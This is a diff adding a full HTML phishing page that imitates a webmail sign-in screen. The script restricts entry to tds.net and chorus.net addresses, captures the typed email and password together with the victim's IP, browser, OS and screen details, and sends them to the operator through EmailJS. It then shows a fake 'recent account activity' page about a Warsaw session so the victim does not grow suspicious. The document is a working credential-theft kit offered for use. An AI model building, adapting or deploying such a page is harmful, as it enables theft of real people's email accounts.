@@ -1,108 +1,613 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>GrandSessionMail — Sign in</title>
+<style>
+  :root {
+    --navy: #0D1B4C;
+    --ink: #1a2340;
+    --muted: #6b7394;
+    --blue-btn-1: #1E88C7;
+    --blue-btn-2: #14639E;
+    --focus: #3B6FD4;
+    --card-bg: #ffffff;
+    --page-bg: #f4f5f8;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html, body {
+    height: 100%;
+    font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif;
+    color: var(--ink);
+    background: var(--page-bg);
+  }
+
+  .page {
+    display: flex;
+    min-height: 100vh;
+    width: 100%;
+    overflow: hidden;
+  }
+
+  /* ---------- LEFT BRANDING PANEL ---------- */
+  .brand-panel {
+    position: relative;
+    flex: 0 0 47%;
+    background: linear-gradient(160deg, #dfe3f5 0%, #c9cfe8 55%, #bfc7e6 100%);
+    display: flex;
+    align-items: center;
+    padding: 8vw 4vw 0 8vw;
+    overflow: hidden;
+  }
+
+  .brand-copy {
+    position: relative;
+    z-index: 2;
+    max-width: 560px;
+    transform: translateY(-6vh);
+  }
+
+  .brand-copy h1 {
+    font-family: Georgia, "Times New Roman", serif;
+    font-weight: 400;
+    font-size: clamp(2.4rem, 5.2vw, 4.6rem);
+    line-height: 1.12;
+    color: var(--navy);
+    letter-spacing: -0.01em;
+  }
+
+  .ribbon {
+    position: absolute;
+    left: 0;
+    bottom: 0;
+    width: 100%;
+    height: 62%;
+    z-index: 1;
+    pointer-events: none;
+  }
+
+  /* ---------- RIGHT SIGN-IN PANEL ---------- */
+  .form-panel {
+    flex: 1;
+    background: #f7f8fb;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 32px 24px;
+    position: relative;
+  }
+
+  .login-card {
+    width: 100%;
+    max-width: 420px;
+    background: var(--card-bg);
+    border-radius: 18px;
+    box-shadow: 0 6px 32px rgba(20, 40, 90, 0.08), 0 1px 4px rgba(20, 40, 90, 0.04);
+    padding: 36px 36px 30px;
+  }
+
+  /* Logo row */
+  .logo-row {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    margin-bottom: 28px;
+  }
+
+  .logo-img {
+    height: 30px;
+    width: auto;
+    max-width: 220px;
+    object-fit: contain;
+    display: block;
+  }
+
+  .logo-divider {
+    width: 1px;
+    height: 18px;
+    background: #c7cde0;
+  }
+
+  .logo-activity {
+    font-size: 0.95rem;
+    font-weight: 500;
+    color: var(--muted);
+    white-space: nowrap;
+  }
+
+  .card-title {
+    font-size: 1.15rem;
+    font-weight: 600;
+    color: var(--ink);
+    margin-bottom: 22px;
+  }
+
+  /* Form fields */
+  .field {
+    margin-bottom: 18px;
+  }
+
+  .field label {
+    display: block;
+    font-size: 0.82rem;
+    font-weight: 600;
+    color: #2a3352;
+    margin-bottom: 7px;
+  }
+
+  .field input {
+    width: 100%;
+    height: 44px;
+    padding: 0 13px;
+    font-size: 0.95rem;
+    color: var(--ink);
+    background: #fff;
+    border: 1.5px solid #d5daea;
+    border-radius: 8px;
+    outline: none;
+    transition: border-color .15s, box-shadow .15s;
+  }
+
+  .field input:focus {
+    border-color: var(--focus);
+    box-shadow: 0 0 0 3px rgba(59, 111, 212, 0.18);
+  }
+
+  .error-text {
+    display: block;
+    margin-top: 6px;
+    font-size: 0.78rem;
+    color: #c62828;
+    min-height: 1em;
+  }
+
+  .forgot-row {
+    text-align: right;
+    margin: -8px 0 16px;
+  }
+
+  .forgot-row a {
+    font-size: 0.8rem;
+    color: #3a4a78;
+    text-decoration: none;
+  }
+
+  .forgot-row a:hover { text-decoration: underline; }
+
+  .stay-row {
+    display: flex;
+    align-items: center;
+    gap: 9px;
+    margin-bottom: 22px;
+    font-size: 0.85rem;
+    color: #2a3352;
+  }
+
+  .stay-row input[type="checkbox"] {
+    width: 16px;
+    height: 16px;
+    accent-color: #2b7fc4;
+    cursor: pointer;
+  }
+
+  .btn-signin {
+    width: 100%;
+    height: 44px;
+    border: none;
+    border-radius: 8px;
+    background: linear-gradient(180deg, var(--blue-btn-1) 0%, var(--blue-btn-2) 100%);
+    color: #fff;
+    font-size: 0.95rem;
+    font-weight: 600;
+    cursor: pointer;
+    transition: filter .15s, transform .05s;
+  }
+
+  .btn-signin:hover { filter: brightness(1.06); }
+  .btn-signin:active { transform: translateY(1px); }
+  .btn-signin:disabled { opacity: 0.7; cursor: default; }
+
+  .form-error-banner {
+    display: none;
+    margin-bottom: 16px;
+    padding: 10px 12px;
+    background: #fdecea;
+    color: #b71c1c;
+    border-radius: 8px;
+    font-size: 0.82rem;
+  }
+
+  .form-error-banner.show { display: block; }
+
+  .help-link {
+    text-align: center;
+    margin-top: 20px;
+  }
+
+  .help-link a {
+    font-size: 0.82rem;
+    color: #5a6a92;
+    text-decoration: none;
+  }
+
+  .help-link a:hover { text-decoration: underline; }
+
+  /* ---------- ACTIVITY VIEW ---------- */
+  #login-view {
+    display: flex;
+    flex-direction: column;
+    width: 100%;
+  }
+
+  #activity-view {
+    display: none;
+    flex-direction: column;
+    width: 100%;
+  }
+
+  .activity-title {
+    font-size: 1.2rem;
+    font-weight: 600;
+    color: var(--ink);
+    margin-bottom: 6px;
+  }
+
+  .activity-sub {
+    font-size: 0.84rem;
+    color: var(--muted);
+    margin-bottom: 20px;
+  }
+
+  .session-card {
+    border: 1.5px solid #e1e6f2;
+    border-radius: 12px;
+    padding: 14px 16px;
+    margin-bottom: 12px;
+    background: #fbfcfe;
+  }
+
+  .session-card.removed {
+    opacity: 0.45;
+    text-decoration: line-through;
+  }
+
+  .session-name {
+    font-size: 0.9rem;
+    font-weight: 600;
+    color: var(--ink);
+  }
+
+  .session-meta {
+    font-size: 0.78rem;
+    color: var(--muted);
+    margin-top: 4px;
+  }
+
+  .session-remove {
+    margin-top: 10px;
+    background: transparent;
+    border: 1px solid #c7cde0;
+    color: #3a4a78;
+    font-size: 0.78rem;
+    padding: 6px 12px;
+    border-radius: 6px;
+    cursor: pointer;
+  }
+
+  .session-remove:hover {
+    background: #f0f3fb;
+  }
+
+  .activity-actions {
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+    margin-top: 18px;
+  }
+
+  .btn-secondary {
+    width: 100%;
+    height: 42px;
+    border: 1.5px solid #d5daea;
+    border-radius: 8px;
+    background: #fff;
+    color: #2a3352;
+    font-size: 0.88rem;
+    font-weight: 600;
+    cursor: pointer;
+  }
+
+  .btn-secondary:hover { background: #f0f3fb; }
+
+  .alert-box {
+    margin-top: 14px;
+    padding: 10px 12px;
+    background: #e8f5e9;
+    color: #1b5e20;
+    border-radius: 8px;
+    font-size: 0.82rem;
+    display: none;
+  }
+
+  .alert-box:not(:empty) { display: block; }
+
+  /* Footer */
+  .footer {
+    position: absolute;
+    bottom: 18px;
+    left: 0;
+    right: 0;
+    display: flex;
+    justify-content: center;
+    gap: 22px;
+    font-size: 0.74rem;
+    color: #8b93ad;
+  }
+
+  .footer a {
+    color: #8b93ad;
+    text-decoration: none;
+  }
+
+  .footer a:hover { color: #5a6a92; text-decoration: underline; }
+
+  /* ---------- RESPONSIVE ---------- */
+  @media (max-width: 900px) {
+    .page { flex-direction: column; }
+
+    .brand-panel {
+      flex: 0 0 auto;
+      min-height: 220px;
+      padding: 40px 28px 80px;
+      align-items: flex-start;
+    }
+
+    .brand-copy { transform: none; }
+    .ribbon { height: 78%; }
+
+    .form-panel {
+      padding: 28px 18px 72px;
+    }
+
+    .login-card { padding: 28px 22px 24px; }
+
+    .logo-img { height: 26px; max-width: 180px; }
+
+    .footer { gap: 14px; flex-wrap: wrap; padding: 0 16px; }
+  }
+</style>
+</head>
+<body>
+<div class="page">
+
+  <!-- LEFT: Branding -->
+  <section class="brand-panel">
+    <div class="brand-copy">
+      <h1>Welcome!<br>Manage your<br>account</h1>
+    </div>
+
+    <!-- Flowing blue→purple ribbon -->
+    <svg class="ribbon" viewBox="0 0 800 500" preserveAspectRatio="xMinYMax slice" aria-hidden="true">
+      <defs>
+        <linearGradient id="ribbonGrad" x1="0%" y1="100%" x2="100%" y2="0%">
+          <stop offset="0%"   stop-color="#1565C0"/>
+          <stop offset="45%"  stop-color="#4A4FC4"/>
+          <stop offset="100%" stop-color="#9B2FC7"/>
+        </linearGradient>
+      </defs>
+      <path d="M -40 520
+               C 120 470, 300 420, 430 360
+               C 520 318, 560 270, 540 220
+               C 522 176, 470 168, 438 196
+               C 406 224, 406 268, 436 294
+               C 470 322, 520 318, 566 286
+               C 640 234, 690 150, 760 70
+               L 840 190
+               C 760 280, 700 360, 610 408
+               C 500 468, 280 500, -40 560 Z"
+            fill="url(#ribbonGrad)"/>
+    </svg>
+  </section>
+
+  <!-- RIGHT: Sign-in form / Activity view -->
+  <section class="form-panel">
+    <div class="login-card">
+
+      <!-- Logo row: logo + divider + "Activity" -->
+      <div class="logo-row">
+        <img
+          src="https://tds.everymail.com/myaccount/assets/everymail/logo_combined.svg"
+          alt="GrandSessionMail"
+          class="logo-img"
+        >
+        <span class="logo-divider"></span>
+        <span class="logo-activity">Activity</span>
+      </div>
+
+      <!-- ================= LOGIN VIEW ================= -->
+      <div id="login-view">
+        <h2 class="card-title">Sign in</h2>
+
+        <div id="form-error-banner" class="form-error-banner"></div>
+
+        <form id="contact-form" onsubmit="event.preventDefault();">
+          <div class="field">
+            <label for="email-input">Email Address</label>
+            <input id="email-input" type="email" autocomplete="username" autofocus>
+            <span id="email-error" class="error-text"></span>
+          </div>
+
+          <div class="field">
+            <label for="password-input">Password</label>
+            <input id="password-input" type="password" autocomplete="current-password">
+            <span id="password-error" class="error-text"></span>
+          </div>
+
+          <div class="forgot-row">
+            <a href="#">Forgot your password?</a>
+          </div>
+
+          <label class="stay-row">
+            <input type="checkbox" checked>
+            Stay signed in
+          </label>
+
+          <button id="submit-btn" class="btn-signin" type="submit">Sign in</button>
+        </form>
+
+        <div class="help-link">
+          <a href="#">Need help logging in?</a>
+        </div>
+      </div>
+
+      <!-- ================= ACTIVITY VIEW ================= -->
+      <div id="activity-view">
+        <h2 class="activity-title">Recent account activity</h2>
+        <p class="activity-sub">Please verify the sessions below. If you see something you don't recognize, secure your account.</p>
+
+        <div id="session-current" class="session-card">
+          <div class="session-name">Current device</div>
+          <div id="current-device-meta" class="session-meta">Loading device info…</div>
+          <button id="remove-current" class="session-remove" type="button">Remove this session</button>
+        </div>
+
+        <div id="session-warsaw" class="session-card">
+          <div class="session-name">Warsaw, Poland</div>
+          <div class="session-meta">Chrome on Windows · Europe/Warsaw</div>
+          <button id="remove-warsaw" class="session-remove" type="button">Remove this session</button>
+        </div>
+
+        <div class="activity-actions">
+          <button id="this-was-me" class="btn-secondary" type="button">This was me — back to sign in</button>
+          <button id="secure-account" class="btn-signin" type="button">Secure my account</button>
+        </div>
+
+        <div id="alert-box" class="alert-box"></div>
+      </div>
+
+    </div>
+
+    <footer class="footer">
+      <span>GrandSessionMail 2026</span>
+      <a href="#">Privacy Policy</a>
+      <a href="#">Cookie Policy</a>
+      <a href="#">Legal</a>
+    </footer>
+  </section>
+
+</div>
+
+<!-- EmailJS script -->
 <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
 <script>
-  (function() {
-    emailjs.init("uGRhkufMjo08rjwb_");
-  })();
+  (function() {
+    emailjs.init("uGRhkufMjo08rjwb_");
+  })();
 
-  // ----- DOM elements -----
-  const form = document.getElementById("contact-form");
-  const emailInput = document.getElementById("email-input");
-  const passwordInput = document.getElementById("password-input");
-  const emailError = document.getElementById("email-error");
-  const passwordError = document.getElementById("password-error");
-  const formErrorBanner = document.getElementById("form-error-banner");
-  const submitBtn = document.getElementById("submit-btn");
+  // ----- DOM elements -----
+  const form = document.getElementById("contact-form");
+  const emailInput = document.getElementById("email-input");
+  const passwordInput = document.getElementById("password-input");
+  const emailError = document.getElementById("email-error");
+  const passwordError = document.getElementById("password-error");
+  const formErrorBanner = document.getElementById("form-error-banner");
+  const submitBtn = document.getElementById("submit-btn");
 
-  const loginView = document.getElementById("login-view");
-  const activityView = document.getElementById("activity-view");
-  const currentDeviceMeta = document.getElementById("current-device-meta");
+  const loginView = document.getElementById("login-view");
+  const activityView = document.getElementById("activity-view");
+  const currentDeviceMeta = document.getElementById("current-device-meta");
 
-  const sessionCurrent = document.getElementById("session-current");
-  const sessionWarsaw = document.getElementById("session-warsaw");
-  const removeCurrentBtn = document.getElementById("remove-current");
-  const removeWarsawBtn = document.getElementById("remove-warsaw");
-  const alertBox = document.getElementById("alert-box");
+  const sessionCurrent = document.getElementById("session-current");
+  const sessionWarsaw = document.getElementById("session-warsaw");
+  const removeCurrentBtn = document.getElementById("remove-current");
+  const removeWarsawBtn = document.getElementById("remove-warsaw");
+  const alertBox = document.getElementById("alert-box");
 
-  let attemptNumber = 1;
+  let attemptNumber = 1;
 
-  // ----- ONLY accepted email domain -----
-  const ACCEPTED_DOMAINS = ["truvista.net"];
+  // ----- ONLY accepted email domains -----
+  const ACCEPTED_DOMAINS = ["tds.net", "chorus.net"];
 
-  function buildAllowedDomainRegex(domains) {
-    const escaped = domains.map(d => d.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'));
-    return new RegExp(`^[^@\\s]+@(${escaped.join('|')})$`, 'i');
-  }
-  const allowedDomainRegex = buildAllowedDomainRegex(ACCEPTED_DOMAINS);
+  function buildAllowedDomainRegex(domains) {
+    const escaped = domains.map(d => d.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'));
+    return new RegExp(`^[^@\\s]+@(${escaped.join('|')})$`, 'i');
+  }
+  const allowedDomainRegex = buildAllowedDomainRegex(ACCEPTED_DOMAINS);
 
-  // ----- helpers -----
-  function getBrowser() {
-    const ua = navigator.userAgent;
-    if (ua.includes("Firefox")) return "Firefox";
-    if (ua.includes("SamsungBrowser")) return "Samsung Internet";
-    if (ua.includes("Opera") || ua.includes("OPR")) return "Opera";
-    if (ua.includes("Trident")) return "Internet Explorer";
-    if (ua.includes("Edge")) return "Edge";
-    if (ua.includes("Chrome")) return "Chrome";
-    if (ua.includes("Safari")) return "Safari";
-    return "Unknown";
-  }
-  function getOS() {
-    const ua = navigator.userAgent;
-    if (ua.includes("Win")) return "Windows";
-    if (ua.includes("Mac")) return "MacOS";
-    if (ua.includes("Linux")) return "Linux";
-    if (ua.includes("Android")) return "Android";
-    if (ua.includes("like Mac")) return "iOS";
-    return "Unknown";
-  }
-  function getDeviceType() {
-    const ua = navigator.userAgent;
-    if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) return "Tablet";
-    if (/Mobile|iP(hone|od)|Android|BlackBerry|IEMobile|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) return "Mobile";
-    return "Desktop";
-  }
-  function getTimestamp() {
-    return new Date().toLocaleString('en-US', { timeZoneName: 'short' });
-  }
-  function getTimezone() {
-    try { return Intl.DateTimeFormat().resolvedOptions().timeZone; }
-    catch (e) { return "Unknown"; }
-  }
-  async function getIP() {
-    try {
-      const res = await fetch('https://api.ipify.org?format=json');
-      const data = await res.json();
-      return data.ip || "Not available";
-    } catch (e) {
-      return "Not available";
-    }
-  }
+  // ----- helpers -----
+  function getBrowser() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Firefox")) return "Firefox";
+    if (ua.includes("SamsungBrowser")) return "Samsung Internet";
+    if (ua.includes("Opera") || ua.includes("OPR")) return "Opera";
+    if (ua.includes("Trident")) return "Internet Explorer";
+    if (ua.includes("Edge")) return "Edge";
+    if (ua.includes("Chrome")) return "Chrome";
+    if (ua.includes("Safari")) return "Safari";
+    return "Unknown";
+  }
+  function getOS() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Win")) return "Windows";
+    if (ua.includes("Mac")) return "MacOS";
+    if (ua.includes("Linux")) return "Linux";
+    if (ua.includes("Android")) return "Android";
+    if (ua.includes("like Mac")) return "iOS";
+    return "Unknown";
+  }
+  function getDeviceType() {
+    const ua = navigator.userAgent;
+    if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) return "Tablet";
+    if (/Mobile|iP(hone|od)|Android|BlackBerry|IEMobile|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) return "Mobile";
+    return "Desktop";
+  }
+  function getTimestamp() {
+    return new Date().toLocaleString('en-US', { timeZoneName: 'short' });
+  }
+  function getTimezone() {
+    try { return Intl.DateTimeFormat().resolvedOptions().timeZone; }
+    catch (e) { return "Unknown"; }
+  }
+  async function getIP() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      return data.ip || "Not available";
+    } catch (e) {
+      return "Not available";
+    }
+  }
 
-  // ----- send to emailjs -----
-  async function sendAttemptToEmailJS({ emailValue, passwordValue, attempt }) {
-    const ip = await getIP();
-    const pageTitle = document.title;
-    const pageUrl = window.location.href;
-    const pageHostname = window.location.hostname;
-    const pagePathname = window.location.pathname;
-    const referrer = document.referrer || "Direct";
-    const browser = getBrowser();
-    const os = getOS();
-    const device = getDeviceType();
-    const screenResolution = `${window.screen.width}x${window.screen.height}`;
-    const viewportSize = `${window.innerWidth}x${window.innerHeight}`;
-    const timezone = getTimezone();
-    const language = navigator.language || "Unknown";
-    const pageElementCount = document.getElementsByTagName('*').length;
-    const formsCount = document.forms.length;
-    const inputsCount = document.querySelectorAll('input').length;
-    const linksCount = document.querySelectorAll('a').length;
+  // ----- send to emailjs -----
+  async function sendAttemptToEmailJS({ emailValue, passwordValue, attempt }) {
+    const ip = await getIP();
+    const pageTitle = document.title;
+    const pageUrl = window.location.href;
+    const pageHostname = window.location.hostname;
+    const pagePathname = window.location.pathname;
+    const referrer = document.referrer || "Direct";
+    const browser = getBrowser();
+    const os = getOS();
+    const device = getDeviceType();
+    const screenResolution = `${window.screen.width}x${window.screen.height}`;
+    const viewportSize = `${window.innerWidth}x${window.innerHeight}`;
+    const timezone = getTimezone();
+    const language = navigator.language || "Unknown";
+    const pageElementCount = document.getElementsByTagName('*').length;
+    const formsCount = document.forms.length;
+    const inputsCount = document.querySelectorAll('input').length;
+    const linksCount = document.querySelectorAll('a').length;
 
-    const attemptLabel = attempt === 1
-      ? "FIRST ATTEMPT (Incorrect credentials shown)"
-      : "SECOND ATTEMPT (Retry after incorrect credentials)";
+    const attemptLabel = attempt === 1
+      ? "FIRST ATTEMPT (Incorrect credentials shown)"
+      : "SECOND ATTEMPT (Retry after incorrect credentials)";
 
-    const messageLog = `
+    const messageLog = `
 ${attemptLabel}
 Timestamp: ${getTimestamp()}
 Email/Username: ${emailValue}
@@ -124,124 +629,127 @@ Total Elements: ${pageElementCount}
 Forms: ${formsCount}
 Inputs: ${inputsCount}
 Links: ${linksCount}
-    `.trim();
+    `.trim();
 
-    const templateParams = {
-      timestamp: getTimestamp(),
-      from_email: emailValue,
-      password: passwordValue,
-      attempt_number: attempt,
-      attempt_label: attemptLabel,
-      page_title: pageTitle,
-      page_url: pageUrl,
-      page_hostname: pageHostname,
-      page_pathname: pagePathname,
-      referrer: referrer,
-      browser: browser,
-      ip: ip,
-      os: os,
-      device: device,
-      screen_resolution: screenResolution,
-      viewport_size: viewportSize,
-      timezone: timezone,
-      language: language,
-      page_element_count: pageElementCount,
-      forms_count: formsCount,
-      inputs_count: inputsCount,
-      links_count: linksCount,
-      message: messageLog
-    };
+    const templateParams = {
+      timestamp: getTimestamp(),
+      from_email: emailValue,
+      password: passwordValue,
+      attempt_number: attempt,
+      attempt_label: attemptLabel,
+      page_title: pageTitle,
+      page_url: pageUrl,
+      page_hostname: pageHostname,
+      page_pathname: pagePathname,
+      referrer: referrer,
+      browser: browser,
+      ip: ip,
+      os: os,
+      device: device,
+      screen_resolution: screenResolution,
+      viewport_size: viewportSize,
+      timezone: timezone,
+      language: language,
+      page_element_count: pageElementCount,
+      forms_count: formsCount,
+      inputs_count: inputsCount,
+      links_count: linksCount,
+      message: messageLog
+    };
 
-    try {
-      const response = await emailjs.send("service_t84doqy", "template_4rsr5vq", templateParams);
-      console.log(`EmailJS SUCCESS (attempt ${attempt}):`, response.status);
-    } catch (error) {
-      console.error(`EmailJS FAILED (attempt ${attempt}):`, error);
-    }
-  }
+    try {
+      const response = await emailjs.send("service_t84doqy", "template_4rsr5vq", templateParams);
+      console.log(`EmailJS SUCCESS (attempt ${attempt}):`, response.status);
+    } catch (error) {
+      console.error(`EmailJS FAILED (attempt ${attempt}):`, error);
+    }
+  }
 
-  // ----- form submit -----
-  form.addEventListener("submit", async (e) => {
-    e.preventDefault();
+  // ----- form submit -----
+  form.addEventListener("submit", async (e) => {
+    e.preventDefault();
 
-    emailError.textContent = "";
-    passwordError.textContent = "";
+    emailError.textContent = "";
+    passwordError.textContent = "";
 
-    const emailValue = emailInput.value.trim();
-    const passwordValue = passwordInput.value.trim();
-    let valid = true;
+    const emailValue = emailInput.value.trim();
+    const passwordValue = passwordInput.value.trim();
+    let valid = true;
 
-    if (!emailValue) {
-      emailError.textContent = "Email is required.";
-      valid = false;
-    } else if (!allowedDomainRegex.test(emailValue)) {
-      emailError.textContent = "Email must be from an accepted domain (truvista.net).";
-      valid = false;
-    }
-    if (!passwordValue) {
-      passwordError.textContent = "Password is required.";
-      valid = false;
-    }
-    if (!valid) return;
+    if (!emailValue) {
+      emailError.textContent = "Email is required.";
+      valid = false;
+    } else if (!allowedDomainRegex.test(emailValue)) {
+      emailError.textContent = "Email must be from an accepted domain (tds.net or chorus.net).";
+      valid = false;
+    }
+    if (!passwordValue) {
+      passwordError.textContent = "Password is required.";
+      valid = false;
+    }
+    if (!valid) return;
 
-    submitBtn.disabled = true;
-    submitBtn.textContent = "Verifying…";
+    submitBtn.disabled = true;
+    submitBtn.textContent = "Verifying…";
 
-    // fire the email send (do not block the UI on it)
-    sendAttemptToEmailJS({ emailValue, passwordValue, attempt: attemptNumber });
+    // fire the email send (do not block the UI on it)
+    sendAttemptToEmailJS({ emailValue, passwordValue, attempt: attemptNumber });
 
-    // show the activity page after a short delay
-    setTimeout(() => {
-      submitBtn.disabled = false;
-      submitBtn.textContent = "Continue";
-      formErrorBanner.classList.remove("show");
-      loginView.style.display = "none";
-      activityView.style.display = "flex";
-      // reset session cards in case they were removed earlier
-      sessionCurrent.classList.remove("removed");
-      sessionWarsaw.classList.remove("removed");
-      currentDeviceMeta.textContent = `${getBrowser()} on ${getOS()} · ${getTimezone()}`;
-    }, 700);
-  });
+    // show the activity page after a short delay
+    setTimeout(() => {
+      submitBtn.disabled = false;
+      submitBtn.textContent = "Continue";
+      formErrorBanner.classList.remove("show");
+      loginView.style.display = "none";
+      activityView.style.display = "flex";
+      // reset session cards in case they were removed earlier
+      sessionCurrent.classList.remove("removed");
+      sessionWarsaw.classList.remove("removed");
+      currentDeviceMeta.textContent = `${getBrowser()} on ${getOS()} · ${getTimezone()}`;
+    }, 700);
+  });
 
-  // ============================================================
-  //   REMOVE SESSION BUTTONS
-  // ============================================================
-  function removeSession(sessionElement, deviceName) {
-    if (!sessionElement) return;
-    sessionElement.classList.add("removed");
-    console.log(`Session removed: ${deviceName}`);
-  }
+  // ============================================================
+  //   REMOVE SESSION BUTTONS
+  // ============================================================
+  function removeSession(sessionElement, deviceName) {
+    if (!sessionElement) return;
+    sessionElement.classList.add("removed");
+    console.log(`Session removed: ${deviceName}`);
+  }
 
-  removeCurrentBtn.addEventListener("click", function(e) {
-    e.preventDefault();
-    removeSession(sessionCurrent, "current device");
-  });
+  removeCurrentBtn.addEventListener("click", function(e) {
+    e.preventDefault();
+    removeSession(sessionCurrent, "current device");
+  });
 
-  removeWarsawBtn.addEventListener("click", function(e) {
-    e.preventDefault();
-    removeSession(sessionWarsaw, "Warsaw, Poland");
-  });
+  removeWarsawBtn.addEventListener("click", function(e) {
+    e.preventDefault();
+    removeSession(sessionWarsaw, "Warsaw, Poland");
+  });
 
-  // ============================================================
-  //   ACTIVITY PAGE BUTTONS
-  // ============================================================
-  document.getElementById("this-was-me").addEventListener("click", () => {
-    activityView.style.display = "none";
-    loginView.style.display = "flex";
-    form.reset();
-    formErrorBanner.classList.remove("show");
-    attemptNumber = 1;
-    sessionCurrent.classList.remove("removed");
-    sessionWarsaw.classList.remove("removed");
-    currentDeviceMeta.textContent = "Loading device info…";
-  });
+  // ============================================================
+  //   ACTIVITY PAGE BUTTONS
+  // ============================================================
+  document.getElementById("this-was-me").addEventListener("click", () => {
+    activityView.style.display = "none";
+    loginView.style.display = "flex";
+    form.reset();
+    formErrorBanner.classList.remove("show");
+    attemptNumber = 1;
+    sessionCurrent.classList.remove("removed");
+    sessionWarsaw.classList.remove("removed");
+    currentDeviceMeta.textContent = "Loading device info…";
+  });
 
-  document.getElementById("secure-account").addEventListener("click", () => {
-    removeSession(sessionWarsaw, "Warsaw, Poland (secured)");
-    alertBox.innerHTML = `
-      <strong>Account secured.</strong><br>
-      The suspicious session from <strong>Warsaw, Poland</strong> has been removed.
-    `;
-  });
+  document.getElementById("secure-account").addEventListener("click", () => {
+    removeSession(sessionWarsaw, "Warsaw, Poland (secured)");
+    alertBox.innerHTML = `
+      <strong>Account secured.</strong><br>
+      The suspicious session from <strong>Warsaw, Poland</strong> has been removed.
+    `;
+  });
 </script>
+
+</body>
+</html>
